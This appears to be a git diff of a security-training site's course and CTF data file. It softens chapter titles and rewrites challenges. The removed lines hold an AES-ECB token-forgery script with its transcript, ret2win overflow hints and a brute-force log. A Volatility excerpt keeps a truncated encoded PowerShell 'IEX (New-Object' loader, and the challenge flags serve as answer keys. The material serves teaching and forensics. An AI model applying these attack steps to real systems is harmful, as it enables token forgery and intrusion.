@@ -87,8 +87,8 @@ const MODULES = [
     "titleEn": "Programming Fundamentals",
     "icon": "⌨",
     "color": "#00ff41",
-    "desc": "Python 核心语法、Socket/Scapy 网络编程、Linux Shell 自动化、C 语言指针与内存安全、正则 ReDoS 防御、高并发异步扫描与安全算法实战",
-    "descEn": "Python core syntax, Socket/Scapy network programming, Linux Shell automation, C pointers & memory safety, ReDoS mitigation, high-concurrency scanning & security algorithms",
+    "desc": "Python 日志分析、文件处理、Socket 与 HTTP、Shell 自动化、C 内存安全、正则与安全数据结构",
+    "descEn": "Python log analysis, file I/O, sockets and HTTP, Shell automation, C memory safety, regex, and security data structures",
     "chapters": [
       {
         "id": "prog-01",
@@ -145,30 +145,32 @@ const MODULES = [
       },
       {
         "id": "prog-02",
-        "title": "Python 网络编程与 PoC 工具开发",
-        "titleEn": "Python Network Programming & PoC Development",
+        "title": "Python 进阶：从文件到网络",
+        "titleEn": "Python beyond the basics: files to networks",
         "difficulty": 2,
         "sections": [
           {
             "id": "prog-02-01",
-            "title": "底层 Socket 编程与 TCP 端口探测",
-            "titleEn": "Raw Socket Communication & TCP Port Scanning",
+            "title": "文件读写与 JSON：保存日志分析结果",
+            "titleEn": "File I/O and JSON: save the log analysis report",
             "type": "article",
-            "contentKey": "prog-02-01"
+            "contentKey": "prog-02-01",
+            "quizVersion": 2
           },
           {
             "id": "prog-02-02",
-            "title": "Scapy 数据包嗅探、构造与 ARP 欺骗",
-            "titleEn": "Packet Crafting, Sniffing & ARP Poisoning",
+            "title": "TCP Socket：连接探测与服务横幅",
+            "titleEn": "TCP sockets: connection probes and service banners",
             "type": "article",
             "contentKey": "prog-02-02"
           },
           {
             "id": "prog-02-03",
-            "title": "Requests 库应用与 Web 漏洞利用脚本开发",
-            "titleEn": "HTTP Client Automation & Exploit Development",
+            "title": "HTTP 客户端：用 Requests 读取日志报告",
+            "titleEn": "HTTP clients: fetch the log report with Requests",
             "type": "article",
-            "contentKey": "prog-02-03"
+            "contentKey": "prog-02-03",
+            "quizVersion": 2
           }
         ]
       },
@@ -194,8 +196,8 @@ const MODULES = [
           },
           {
             "id": "prog-03-03",
-            "title": "Cron 计划任务排查与系统基线自动化巡检",
-            "titleEn": "Cron Auditing & Security Baseline Automation",
+            "title": "Shell：自动化主机基线巡检",
+            "titleEn": "Shell: automate a host baseline check",
             "type": "article",
             "contentKey": "prog-03-03"
           }
@@ -209,22 +211,23 @@ const MODULES = [
         "sections": [
           {
             "id": "prog-04-01",
-            "title": "内存虚拟地址空间与栈帧结构剖析",
-            "titleEn": "Virtual Address Space & Stack Frame Layout",
+            "title": "C 内存布局与指针算术",
+            "titleEn": "C memory layout and pointer arithmetic",
             "type": "article",
-            "contentKey": "prog-04-01"
+            "contentKey": "prog-04-01",
+            "quizVersion": 2
           },
           {
             "id": "prog-04-02",
-            "title": "指针运算、数组越界与缓冲区溢出原语",
-            "titleEn": "Pointer Arithmetic, Out-of-Bounds & Buffer Overflows",
+            "title": "堆内存管理、Use-After-Free 与 Double Free",
+            "titleEn": "Heap memory, use-after-free and double free",
             "type": "article",
             "contentKey": "prog-04-02"
           },
           {
             "id": "prog-04-03",
-            "title": "堆内存管理与 Use-After-Free 机制",
-            "titleEn": "Heap Allocation, Double Free & Use-After-Free",
+            "title": "栈缓冲区溢出与安全字符串读入",
+            "titleEn": "Stack buffer overflows and bounded string input",
             "type": "article",
             "contentKey": "prog-04-03"
           }
@@ -289,8 +292,8 @@ const MODULES = [
           },
           {
             "id": "prog-07-02",
-            "title": "哈希碰撞、Bloom Filter 与大规模黑名单过滤",
-            "titleEn": "Hash Collisions, Bloom Filters & Mass Blacklisting",
+            "title": "图的遍历：用 BFS 理解权限路径",
+            "titleEn": "Graph traversal: BFS and privilege paths",
             "type": "article",
             "contentKey": "prog-07-02"
           }
@@ -341,13 +344,15 @@ const MODULES = [
             "id": "net-02-01",
             "title": "Wireshark 捕获与显示过滤",
             "titleEn": "Wireshark Capture & Display Filters",
-            "contentKey": "net-02-01"
+            "contentKey": "net-02-01",
+            "quizVersion": 2
           },
           {
             "id": "net-02-02",
-            "title": "TCP 流重组与 TLS 解密",
-            "titleEn": "TCP Stream Reassembly & TLS Decryption",
-            "contentKey": "net-02-02"
+            "title": "TCP 流重组与 TLS 解密条件",
+            "titleEn": "TCP stream reassembly and TLS decryption requirements",
+            "contentKey": "net-02-02",
+            "quizVersion": 2
           },
           {
             "id": "net-02-03",
@@ -593,9 +598,10 @@ const MODULES = [
           },
           {
             "id": "crypto-06-03",
-            "title": "后量子密码学 (PQC) 与抗量子计算攻击",
-            "titleEn": "Post-Quantum Cryptography & Lattice Ciphers",
-            "contentKey": "crypto-06-03"
+            "title": "后量子密码：威胁模型与 NIST 标准",
+            "titleEn": "Post-quantum cryptography: threat model and NIST standards",
+            "contentKey": "crypto-06-03",
+            "quizVersion": 2
           }
         ]
       }
@@ -618,17 +624,19 @@ const MODULES = [
         "sections": [
           {
             "id": "web-01-01",
-            "title": "SQL 注入大白话原理与闭合测试",
-            "titleEn": "SQLi Fundamentals & Quote Balancing",
+            "title": "SQL 注入防护：参数绑定与条件分组",
+            "titleEn": "SQL injection prevention: binding values and grouping conditions",
             "type": "article",
-            "contentKey": "web-01-01"
+            "contentKey": "web-01-01",
+            "quizVersion": 2
           },
           {
             "id": "web-01-02",
-            "title": "数字型 vs 字符型注入与注释符",
-            "titleEn": "Numeric vs String SQLi & Comments",
+            "title": "安全查询：输入类型、解码与参数绑定",
+            "titleEn": "Safe queries: input types, decoding, and binding",
             "type": "article",
-            "contentKey": "web-01-02"
+            "contentKey": "web-01-02",
+            "quizVersion": 2
           },
           {
             "id": "web-01-03",
@@ -776,10 +784,11 @@ const MODULES = [
           },
           {
             "id": "web-05-02",
-            "title": "CSRF 终极防御：SameSite Cookie 与 Anti-CSRF Token",
-            "titleEn": "Ultimate CSRF Defense: SameSite & Tokens",
+            "title": "CSRF 防御：Cookie 策略与请求令牌",
+            "titleEn": "CSRF defense: cookie policy and request tokens",
             "type": "article",
-            "contentKey": "web-05-02"
+            "contentKey": "web-05-02",
+            "quizVersion": 2
           },
           {
             "id": "web-05-03",
@@ -797,10 +806,11 @@ const MODULES = [
           },
           {
             "id": "web-05-05",
-            "title": "SSRF 终极防御：网络隔离与严格白名单",
-            "titleEn": "Ultimate SSRF Defense: Isolation & Allowlists",
+            "title": "SSRF 防御：校验目的地与限制出站访问",
+            "titleEn": "SSRF defense: validate destinations and restrict egress",
             "type": "article",
-            "contentKey": "web-05-05"
+            "contentKey": "web-05-05",
+            "quizVersion": 2
           }
         ]
       },
@@ -920,10 +930,11 @@ const MODULES = [
           },
           {
             "id": "web-09-02",
-            "title": "OAuth 2.0 授权机制与常见逻辑漏洞",
-            "titleEn": "OAuth 2.0 Architecture & Authorization Flaws",
+            "title": "OAuth 2.0：授权码、重定向与 PKCE",
+            "titleEn": "OAuth 2.0: authorization codes, redirects and PKCE",
             "type": "article",
-            "contentKey": "web-09-02"
+            "contentKey": "web-09-02",
+            "quizVersion": 2
           },
           {
             "id": "web-09-03",
@@ -989,10 +1000,11 @@ const MODULES = [
           },
           {
             "id": "pentest-01-02",
-            "title": "主动扫描与 Nmap 核心探针速查",
-            "titleEn": "Active Scanning & Nmap Mastery",
+            "title": "Nmap 端口状态：用本机服务做对照",
+            "titleEn": "Nmap port states: compare with a local service",
             "type": "article",
-            "contentKey": "pentest-01-02"
+            "contentKey": "pentest-01-02",
+            "quizVersion": 2
           },
           {
             "id": "pentest-01-03",
@@ -1150,9 +1162,10 @@ const MODULES = [
           },
           {
             "id": "malw-01-03",
-            "title": "隔离分析实验室搭建规范",
-            "titleEn": "Analysis Lab Architecture: Host-Only & Snapshots",
-            "contentKey": "malw-01-03"
+            "title": "恶意软件分析环境：先验证隔离",
+            "titleEn": "Malware analysis environments: verify isolation first",
+            "contentKey": "malw-01-03",
+            "quizVersion": 2
           }
         ]
       },
@@ -1308,10 +1321,11 @@ const MODULES = [
         "sections": [
           {
             "id": "ctfg-02-01",
-            "title": "函数栈帧与 Ret2text 实战",
-            "titleEn": "Stack Frame Layout & Ret2text Exploitation",
+            "title": "栈内存安全：边界、字节序和诊断证据",
+            "titleEn": "Stack memory safety: bounds, byte order, and diagnostic evidence",
             "type": "article",
-            "contentKey": "ctfg-02-01"
+            "contentKey": "ctfg-02-01",
+            "quizVersion": 2
           },
           {
             "id": "ctfg-02-02",
@@ -1380,8 +1394,8 @@ const MODULES = [
           },
           {
             "id": "ctfg-04-03",
-            "title": "Node.js 原型链污染与反序列化攻击",
-            "titleEn": "Prototype Pollution & Modern Deserialization Attacks",
+            "title": "原型链污染、条件竞争与二次注入",
+            "titleEn": "Prototype pollution, race conditions and second-order injection",
             "type": "article",
             "contentKey": "ctfg-04-03"
           }
@@ -1438,8 +1452,8 @@ const MODULES = [
           },
           {
             "id": "ctfg-06-03",
-            "title": "压缩包伪加密与磁盘内存深度取证",
-            "titleEn": "Archive Fake-Encryption & Memory/Disk Forensics",
+            "title": "压缩包取证：ZIP 标志位、CRC32 与已知明文",
+            "titleEn": "Archive forensics: ZIP flags, CRC32 and known plaintext",
             "type": "article",
             "contentKey": "ctfg-06-03"
           }
@@ -1579,7 +1593,8 @@ const MODULES = [
             "id": "cloud-04-02",
             "title": "RBAC 角色权限模型与 ServiceAccount 凭据滥用",
             "titleEn": "RBAC Role Models & ServiceAccount Token Abuse",
-            "contentKey": "cloud-04-02"
+            "contentKey": "cloud-04-02",
+            "quizVersion": 2
           },
           {
             "id": "cloud-04-03",
@@ -1597,9 +1612,10 @@ const MODULES = [
         "sections": [
           {
             "id": "cloud-05-01",
-            "title": "云元数据服务攻击与 IAM 临时凭据盗用",
-            "titleEn": "IMDSv1 vs IMDSv2 & Cloud Metadata SSRF / IAM Hijacking",
-            "contentKey": "cloud-05-01"
+            "title": "EC2 实例元数据：IMDSv2 与临时凭据边界",
+            "titleEn": "EC2 instance metadata: IMDSv2 and temporary-credential boundaries",
+            "contentKey": "cloud-05-01",
+            "quizVersion": 2
           },
           {
             "id": "cloud-05-02",
@@ -1663,24 +1679,28 @@ const MODULES = [
         "sections": [
           {
             "id": "dfir-02-01",
-            "title": "NIST/SANS 应急响应生命周期与黄金 4 小时 SOP",
-            "titleEn": "NIST/SANS Incident Response Lifecycle & The Golden 4-Hour SOP",
+            "title": "应急响应：NIST CSF 2.0 与首次处置",
+            "titleEn": "Incident response: NIST CSF 2.0 and initial triage",
             "type": "article",
-            "contentKey": "dfir-02-01"
+            "contentKey": "dfir-02-01",
+            "quizVersion": 2
           },
           {
             "id": "dfir-02-02",
-            "title": "勒索软件紧急处置：网络隔离、进程冻结与加密中断",
-            "titleEn": "Ransomware Emergency Response: Containment, Process Freezing & Interruption",
+            "title": "勒索事件：隔离、保全与恢复验证",
+            "titleEn": "Ransomware response: contain, preserve and verify recovery",
             "type": "article",
-            "contentKey": "dfir-02-02"
+            "contentKey": "dfir-02-02",
+            "quizVersion": 2
           },
           {
             "id": "dfir-02-03",
-            "title": "Linux 应急响应：活跃会话、隐藏进程、异常网络与反向 Shell 排查",
-            "titleEn": "Linux Live Incident Response: Sessions, Hidden Processes & Reverse Shells",
+            "title": "Linux 应急排查：从 SSH 日志还原时间线",
+            "titleEn": "Linux triage: reconstruct an SSH timeline",
             "type": "article",
-            "contentKey": "dfir-02-03"
+            "contentKey": "dfir-02-03",
+            "quizVersion": 2,
+            "hasTask": true
           }
         ]
       },
@@ -1692,10 +1712,11 @@ const MODULES = [
         "sections": [
           {
             "id": "dfir-03-01",
-            "title": "程序执行痕迹：Prefetch, Shimcache, Amcache 与 UserAssist",
-            "titleEn": "Execution Artifacts: Prefetch, Shimcache, Amcache & UserAssist",
+            "title": "程序执行痕迹：Prefetch、Shimcache 与 Amcache",
+            "titleEn": "Execution artifacts: Prefetch, Shimcache and Amcache",
             "type": "article",
-            "contentKey": "dfir-03-01"
+            "contentKey": "dfir-03-01",
+            "quizVersion": 2
           },
           {
             "id": "dfir-03-02",
@@ -1728,10 +1749,11 @@ const MODULES = [
           },
           {
             "id": "dfir-04-02",
-            "title": "Volatility 3 实战：PsList, PsScan, Malfind 与未链接进程猎杀",
-            "titleEn": "Volatility 3 Deep Dive: PsList, PsScan, Malfind & Unlinked Process Hunting",
+            "title": "Volatility 3：交叉验证进程与内存注入线索",
+            "titleEn": "Volatility 3: corroborate process and memory injection findings",
             "type": "article",
-            "contentKey": "dfir-04-02"
+            "contentKey": "dfir-04-02",
+            "quizVersion": 2
           },
           {
             "id": "dfir-04-03",
@@ -1966,23 +1988,22 @@ const CTF_CHALLENGES = [
       "Block Flip",
       "Cut and Paste"
     ],
-    "desc": "你有一个加密 Oracle，可以加密任何你提供的明文（但不能加密 'admin'）。系统将 block_size=16 的 AES-ECB 加密结果作为认证 token。已知用户数据的格式为: email=xxx&uid=10&role=user，你的目标是构造一个 role=admin 的合法 token。",
-    "descEn": "An encryption Oracle using AES-ECB with block_size=16. User data format: email=xxx&uid=10&role=user. Craft a token with role=admin.",
+    "desc": "材料记录了同一密钥下的 ECB 分块结果。根据重复的块标记找出相等的输入块，并解释完整性验证的用途。",
+    "descEn": "Compare repeated block labels from an ECB example. Identify which input blocks are equal and explain why messages need integrity protection.",
     "hints": [
-      "ECB 模式下，相同的 16 字节明文块产生完全相同的密文块",
-      "你可以通过精心设计输入来控制明文块的边界",
-      "先获取 'admin' 块的密文，然后把它拼接到你自己的 token 中替换 'user' 块"
+      "每个字母代表一个完整密文块",
+      "对照第 0 和第 2 块"
     ],
     "hintsEn": [
-      "ECB mode: identical plaintext blocks produce identical ciphertext blocks",
-      "Craft input to align 'admin' at a block boundary",
-      "Get admin block ciphertext, splice it into your token replacing user block"
+      "Each letter represents a full block",
+      "Compare positions 0 and 2"
     ],
-    "writeupEn": "ECB: identical plaintext→identical ciphertext. Craft input so 'admin' fills one block, get its ciphertext, replace 'user' block in token.",
-    "starterCode": "\"\"\"\r\nAES-ECB Cut-and-Paste Attack\r\n\r\n目标: 将 token 中的 role=user 改为 role=admin\r\n格式: email=xxx&uid=10&role=user (block_size=16)\r\n\"\"\"\r\n\r\ndef oracle(plaintext):\r\n    \"\"\"加密 oracle: 发送明文，返回 AES-ECB 加密结果（练习环境用假实现）\"\"\"\r\n    pass\r\n\r\nblock_size = 16\r\n\r\n# Step 1: 构造明文使 'admin' 对齐到块边界并取得其密文块\r\nadmin_payload = 'A' * 10 + 'admin' + '\\x0b' * 11   # 32 字节\r\nadmin_block = oracle(admin_payload)[16:32]\r\n\r\n# Step 2: 获取合法 token（最后一个块是 role=user 的加密）\r\nuser_ct = oracle('A' * 13)\r\n\r\n# Step 3: 拼接 = user 块之前的部分 + admin 块\r\nforged = user_ct[:-16] + admin_block\r\n\r\n# ── 本地练习靶机的完整会话记录（做完上面三步后再对照）──\r\n# >>> oracle(b'A'*10 + b'admin' + b'\\x0b'*11).hex()\r\n#     5f2a..19 | 7c81a3f0d9e2b4456a7c81a3f0d9e2b4   ← block[1] 就是 encrypted('admin'+pad)\r\n# >>> oracle(b'A'*13).hex()\r\n#     91bd..07 | 3e5d8c02f6a19b74d41f5c8e3a6912ab   ← 末块是 encrypted('user'+pad)\r\n# >>> forged = user_token[:-16] + admin_block; submit(forged)\r\n#     {\"uid\":10, \"role\":\"admin\", \"welcome\":\"flag{ecb_p4ngu1n_sl1ced}\"}",
+    "writeupEn": "ECB exposes repeated blocks under the same key. Use supported authenticated encryption when confidentiality and integrity are required and authenticate before processing plaintext.",
+    "starterCode": "Illustrative ECB trace with a fixed key and equal-size blocks\nPositions:          0 | 1 | 2 | 3\nCiphertext labels: A | B | A | C\nObservation: positions 0 and 2 have identical ciphertext blocks\nCase marker: flag{ecb_p4ngu1n_sl1ced}",
     "codeable": true,
     "simulated": false,
-    "materialType": "case"
+    "materialType": "case",
+    "writeup": "同一密钥下 ECB 会暴露重复块。需要保护机密性与完整性时，使用受支持的认证加密，并在处理明文前完成认证检查。"
   },
   {
     "id": "ctf-003",
@@ -2236,8 +2257,8 @@ const CTF_CHALLENGES = [
       "HTML",
       "Steganography"
     ],
-    "desc": "一个看起来普通的个人主页。Flag 就藏在页面上——但你需要找到它藏在哪里。本题的 Code Editor 面板提供了该页面的完整源代码，像审查真实网页一样审查它。",
-    "descEn": "A normal-looking webpage. The flag is hidden somewhere on the page.",
+    "desc": "打开材料面板查看这张示例页面的 HTML 源码，找出注释、属性或普通文本中的线索。记录线索出现的位置。",
+    "descEn": "Open the material panel and inspect this sample HTML source. Locate the clue and record whether it is in a comment, attribute, or visible text.",
     "hints": [
       "flag 藏在网页的代码中，而不是肉眼可见的页面内容里",
       "试试在浏览器中按 F12 打开开发者工具或 Ctrl+U 查看源代码",
@@ -2412,21 +2433,19 @@ const CTF_CHALLENGES = [
       "Volatility",
       "Windows"
     ],
-    "desc": "给你一个 Windows 10 的内存镜像 memory.dmp。系统管理员在被入侵后立刻做了内存转储。使用 Volatility 分析：进程列表、命令行历史、网络连接——然后找到攻击者留下的 flag。",
-    "descEn": "A Windows 10 memory dump. The admin captured it right after a breach. Use Volatility to analyze processes, command history, and network connections to find the attacker's flag.",
+    "desc": "材料是 Volatility 3 的进程命令行输出节选。找出包含写文件操作的命令行，记录 PID、路径与其中的线索。",
+    "descEn": "Read an excerpt of Volatility 3 process command lines. Identify the write operation, its PID, destination path, and clue.",
     "hints": [
-      "使用 Volatility 3 框架分析内存镜像",
-      "先运行 windows.info 确定 Windows 版本，然后查进程列表和命令行",
-      "用 windows.cmdline 或 windows.consoles 查看攻击者执行的命令"
+      "对照 PID 和命令参数",
+      "查找命令里写入文件的参数"
     ],
     "hintsEn": [
-      "Use Volatility 3 framework for memory analysis",
-      "Run windows.info first, then check process list and command lines",
-      "Use windows.cmdline or windows.consoles to find attacker commands"
+      "Compare PID and command-line arguments",
+      "Look for the write redirection"
     ],
-    "writeup": "Step 1: python3 vol.py -f memory.dmp windows.info 确定镜像信息。\nStep 2: python3 vol.py -f memory.dmp windows.pslist 查看进程列表。\nStep 3: python3 vol.py -f memory.dmp windows.cmdline 查看命令行历史，找到 echo 'flag{...}' > note.txt。\nStep 4: python3 vol.py -f memory.dmp windows.filescan | grep note.txt 定位文件。\nStep 5: python3 vol.py -f memory.dmp windows.dumpfiles --virtaddr 0x... 导出文件。\n\n关键命令清单:\n- windows.info / windows.pslist / windows.psscan\n- windows.cmdline / windows.consoles\n- windows.netstat / windows.netscan\n- windows.filescan / windows.dumpfiles\n- windows.malfind (检测恶意代码注入)",
-    "writeupEn": "Volatility workflow: windows.info→pslist→cmdline→filescan→dumpfiles. Find attacker's echo command with the flag.",
-    "starterCode": "$ python3 vol.py -f memory.dmp windows.cmdline\r\nVolatility 3 Framework 2.5.0\r\nPID\tProcess\tArgs\r\n---\t-------\t----\r\n3120\texplorer.exe\tC:\\Windows\\explorer.exe\r\n4523\tcmd.exe\tcmd.exe\r\n4523\tcmd.exe\tcmd.exe /c echo flag{v0l4t1l1ty_m3m_f0r3ns1cs} > C:\\Users\\sqlsvc\\note.txt\r\n5104\tpowershell.exe\tpowershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQ...\r\n5104\tchrome.exe\t\"C:\\Program Files\\Chrome\\chrome.exe\"\r\n\r\n# 攻击者的命令行永远留在内存里 —— 注意 PID 4523 那条 echo。\r\n# 进阶验证: windows.filescan | grep note.txt 后用 windows.dumpfiles 导出该文件内容。",
+    "writeup": "PID 4523 的启动参数包含写入 note.txt 的命令。cmdline 读取进程参数，不是完整命令历史。确认文件实际写入可再对照文件证据。",
+    "writeupEn": "The arguments for PID 4523 contain a write to note.txt. cmdline reads process arguments, not complete shell history. Corroborate a completed write with file evidence.",
+    "starterCode": "$ vol -f memory.dmp windows.cmdline\nVolatility 3 Framework 2.5.0 (excerpt)\nPID     Process          Args\n3120    explorer.exe     C:\\Windows\\explorer.exe\n4523    cmd.exe          cmd.exe /c echo flag{v0l4t1l1ty_m3m_f0r3ns1cs} > C:\\Users\\sqlsvc\\note.txt\n5104    powershell.exe   powershell.exe -enc SQBFAFgAIAAoAE4A...",
     "codeable": false,
     "simulated": false,
     "materialType": "case"
@@ -2448,20 +2467,18 @@ const CTF_CHALLENGES = [
       "Intrusion Detection",
       "SSH"
     ],
-    "desc": "系统管理员发现服务器被入侵，提供了 auth.log 文件。日志显示大量 SSH 登录尝试。分析日志找到攻击者成功登录的证据——攻击者在成功登录后以 root 身份写入了 flag。",
-    "descEn": "Server was compromised. Analyze auth.log showing massive SSH login attempts. Find the attacker's successful login and the flag they wrote as root.",
+    "desc": "材料是一次 SSH 日志排查的筛选结果。按时间关联密码失败、登录成功和随后命令，找出记录中的线索。",
+    "descEn": "Read prefiltered SSH triage records. Correlate failed logins, a success, and the subsequent command by time to identify the recorded clue.",
     "hints": [
-      "用 grep 统计每个 IP 的登录失败次数，找到暴力破解的源 IP",
-      "在 auth.log 中搜索 'Accepted' 找到成功的登录记录",
-      "追踪成功登录后的操作：查看 .bash_history 或 auth.log 中的后续事件"
+      "对照 Failed password 与 Accepted password 的来源和账号",
+      "查看登录成功后的已记录命令"
     ],
     "hintsEn": [
-      "grep to count failed login attempts per IP, find brute force source",
-      "Search 'Accepted' in auth.log for successful logins",
-      "Trace post-login operations in auth.log"
+      "Compare accounts and sources across failures and success",
+      "Read the recorded commands after the successful login"
     ],
     "writeupEn": "Count failures per IP: grep 'Failed password' | sort | uniq -c. Find 'Accepted' login. Trace subsequent commands for flag. Brute force pattern: many rapid failures + one success.",
-    "starterCode": "$ grep \"Failed password\" auth.log | awk '{print $10}' | sort | uniq -c | sort -rn | head -3\r\n  847 45.155.205.233\r\n    3 192.168.1.14\r\n    1 192.168.1.31\r\n\r\n$ grep -B2 -A6 \"Accepted\" auth.log | tail -20\r\nMar 15 00:12:44 srv sshd[8817]: Accepted password for deploy from 45.155.205.233 port 51234 ssh2\r\nMar 15 00:13:02 srv sudo:   deploy : TTY=pts/1 ; USER=root ; COMMAND=/bin/su\r\nMar 15 00:13:07 srv su[9102]: + /dev/pts/1 deploy:root\r\nMar 15 00:13:31 srv root: echo flag{ssh_brut3_f0rc3_d3t3ct3d} > /root/.flag\r\nMar 15 00:13:44 srv auth: privilege escalation succeeded\r\nMar 15 00:14:02 srv sshd[9150]: Accepted publickey for root from 45.155.205.233 port 51290 ssh2\r\n\r\n# 847 次爆破 → 1 次成功 → 提权到 root → 留下 flag。日志不会说谎。",
+    "starterCode": "# 摘录：按来源统计 Failed password 记录\r\n  847 192.0.2.23\r\n    3 192.168.1.14\r\n    1 192.168.1.31\r\n\r\n$ grep -B2 -A6 \"Accepted\" auth.log | tail -20\r\nMar 15 00:12:44 srv sshd[8817]: Accepted password for deploy from 192.0.2.23 port 51234 ssh2\r\nMar 15 00:13:02 srv sudo:   deploy : TTY=pts/1 ; USER=root ; COMMAND=/bin/su\r\nMar 15 00:13:07 srv su[9102]: + /dev/pts/1 deploy:root\r\nMar 15 00:13:31 srv root: echo flag{ssh_brut3_f0rc3_d3t3ct3d} > /root/.flag\r\nMar 15 00:13:44 srv auth: privilege escalation succeeded\r\nMar 15 00:14:02 srv sshd[9150]: Accepted publickey for root from 192.0.2.23 port 51290 ssh2\r\n\r\n# 847 次爆破 → 1 次成功 → 提权到 root → 留下 flag。请结合时间与账号核对关联。",
     "codeable": false,
     "simulated": false,
     "materialType": "case"
@@ -2483,8 +2500,8 @@ const CTF_CHALLENGES = [
       "fls",
       "MFT"
     ],
-    "desc": "给你一个 NTFS 磁盘镜像 disk.img。已知入侵发生在 2024-03-15 14:00-16:00。构建文件系统时间线，找到攻击者在此期间创建/修改的文件——其中包含 flag。",
-    "descEn": "An NTFS disk image. The breach occurred on 2024-03-15 14:00-16:00. Build a filesystem timeline to find files created/modified during that window — one contains the flag.",
+    "desc": "材料是 NTFS 时间线与文件提取记录。以案例使用的时区检查 2024-03-15 14:00–16:00 的项目，定位文件记录号及其内容。",
+    "descEn": "Use the recorded NTFS timeline and extracted file excerpt. Check the 2024-03-15 14:00–16:00 window in the stated timezone and identify the file record and content.",
     "hints": [
       "使用 Sleuth Kit (fls) 或 MFTEcmd 提取 MFT 记录",
       "将时间戳转为可读格式后按时间排序，构建时间线",
@@ -2496,7 +2513,7 @@ const CTF_CHALLENGES = [
       "Focus on the breach window (14:00-16:00), find recently created/modified suspicious files"
     ],
     "writeupEn": "mmls→fls→mactime pipeline. Filter timeline for 2024-03-15 14:00-16:00. Focus on .Created/.Modified events, suspicious filenames. Use icat to extract file contents.",
-    "starterCode": "$ mmls disk.img            # NTFS 分区从扇区 2048 开始\r\n$ fls -o 2048 -r disk.img > fls.out\r\n$ mactime -b bodyfile -z Asia/Shanghai | grep \"2024-03-15\"\r\n\r\n2024-03-15 13:58:41  .r/D 0 <veil>  C:\\Users\\svc\\Documents\\report.docx\r\n2024-03-15 14:07:12  .m.C 0 <veil>  C:\\Windows\\Temp\\svc_installer.exe     ← 可疑创建\r\n2024-03-15 14:09:03  .r/D 0 <veil>  C:\\Windows\\Temp\\svchost32.exe       ← 伪装系统进程\r\n2024-03-15 15:21:57  .r/D 0 <veil>  C:\\Users\\svc\\AppData\\flag.txt       ← 入侵窗口内\r\n2024-03-15 15:22:04  ..C.. 0 <veil>  C:\\Users\\svc\\AppData\\flag.txt\r\n\r\n$ icat -o 2048 disk.img 178204 | head -1\r\nflag{t1m3l1n3_f0r3ns1cs}\r\n\r\n# 入侵窗口 14:00-16:00 内新建的 flag.txt（MFT 记录号 178204）→ icat 提取内容。",
+    "starterCode": "$ mmls disk.img            # NTFS 分区从扇区 2048 开始\r\n$ fls -o 2048 -r -m / disk.img > bodyfile\r\n$ mactime -b bodyfile -z Asia/Shanghai | grep \"2024-03-15\"\r\n\r\n2024-03-15 13:58:41  .r/D 0 <veil>  C:\\Users\\svc\\Documents\\report.docx\r\n2024-03-15 14:07:12  .m.C 0 <veil>  C:\\Windows\\Temp\\svc_installer.exe     ← 可疑创建\r\n2024-03-15 14:09:03  .r/D 0 <veil>  C:\\Windows\\Temp\\svchost32.exe       ← 伪装系统进程\r\n2024-03-15 15:21:57  .r/D 0 <veil>  C:\\Users\\svc\\AppData\\flag.txt       ← 入侵窗口内\r\n2024-03-15 15:22:04  ..C.. 0 <veil>  C:\\Users\\svc\\AppData\\flag.txt\r\n\r\n$ icat -o 2048 disk.img 178204 | head -1\r\nflag{t1m3l1n3_f0r3ns1cs}\r\n\r\n# 入侵窗口 14:00-16:00 内新建的 flag.txt（MFT 记录号 178204）→ icat 提取内容。",
     "codeable": false,
     "simulated": false,
     "materialType": "case"
@@ -2518,8 +2535,8 @@ const CTF_CHALLENGES = [
       "ELF",
       "Beginner"
     ],
-    "desc": "一个 Linux 可执行文件，运行后提示输入密码。如果你的密码正确，程序会输出 flag。尝试在不运行程序的情况下找到密码。",
-    "descEn": "Linux binary that checks a password. Find it without running.",
+    "desc": "材料是 mystery.elf 的 file 和 strings 输出。找出记录中的线索，并区分“字符串存在”与“程序用它验证密码”。",
+    "descEn": "The material contains file and strings output for mystery.elf. Locate the clue and distinguish a string being present from the program using it to validate a password.",
     "hints": [
       "不需要运行程序，先从静态分析开始",
       "使用 strings 命令提取二进制中的可读字符串",
@@ -2589,8 +2606,8 @@ const CTF_CHALLENGES = [
       "Decompilation",
       "dnSpy"
     ],
-    "desc": "给你一个 Windows .NET 可执行文件 license_check.exe。运行后要求输入 License Key，验证通过会输出 flag。使用反编译工具分析验证逻辑，找出正确的 Key 或直接提取 flag。",
-    "descEn": "A Windows .NET executable license_check.exe requires a License Key. Use decompilation tools to analyze the verification logic and extract the flag.",
+    "desc": "阅读 license_check.exe 的反编译节选，追踪验证分支和其中的字面量。提交记录中可核对的 flag。",
+    "descEn": "Read a decompiled excerpt of license_check.exe. Trace the verification branch and its literals to identify the recorded flag.",
     "hints": [
       ".NET 程序几乎可以被完美反编译回 C# 源代码",
       "使用 dnSpy 或 ILSpy 打开 exe 文件",
@@ -2624,8 +2641,8 @@ const CTF_CHALLENGES = [
       "APK Analysis",
       "jadx"
     ],
-    "desc": "给你一个 Android APK 文件 crackme.apk。安装后是一个密码验证应用，输入正确密码显示 flag。分析 APK 找到正确的密码或直接提取 flag。",
-    "descEn": "An Android APK crackme.apk is a password verification app. Analyze it to find the correct password or extract the flag directly.",
+    "desc": "阅读 APK 的反编译节选。查找校验函数使用的字符串，并标出 flag 对应的分支。",
+    "descEn": "Read decompiled APK excerpts. Find the string used by the check and identify the flag branch.",
     "hints": [
       "APK 本质上是一个 ZIP 文件，可以直接解压",
       "用 jadx-gui 打开 APK 可以反编译为可读的 Java 代码",
@@ -2659,21 +2676,19 @@ const CTF_CHALLENGES = [
       "Buffer Overflow",
       "ret2win"
     ],
-    "desc": "给你一个 ELF 文件 vuln。运行后接收输入然后退出。但是反汇编会发现一个从未被调用的 win() 函数——调用它就能拿到 flag。构造 Payload 覆盖返回地址跳转到 win()。",
-    "descEn": "ELF with unused win() function. Overflow buffer to redirect to win().",
+    "desc": "材料记录了一次栈缓冲区越界。根据容量和诊断找到第一个越界写入的位置，再指出能覆盖这个边界的回归用例。",
+    "descEn": "Review a recorded stack buffer write. Identify the first out-of-bounds byte and the regression cases that cover the boundary.",
     "hints": [
-      "用 checksec 检查保护措施（可能 NX 开启但 PIE 关闭）",
-      "用 objdump -d 或 readelf -s 找 win() 函数的地址",
-      "用 pwntools cyclic 和 pattern_offset 找到覆盖返回地址需要的偏移量"
+      "按从零开始的偏移计算最后一个合法位置",
+      "对照容量与实际写入长度"
     ],
     "hintsEn": [
-      "checksec for protections",
-      "objdump -d to find win() address",
-      "pwntools cyclic/pattern_offset for offset"
+      "Count the last valid offset from zero",
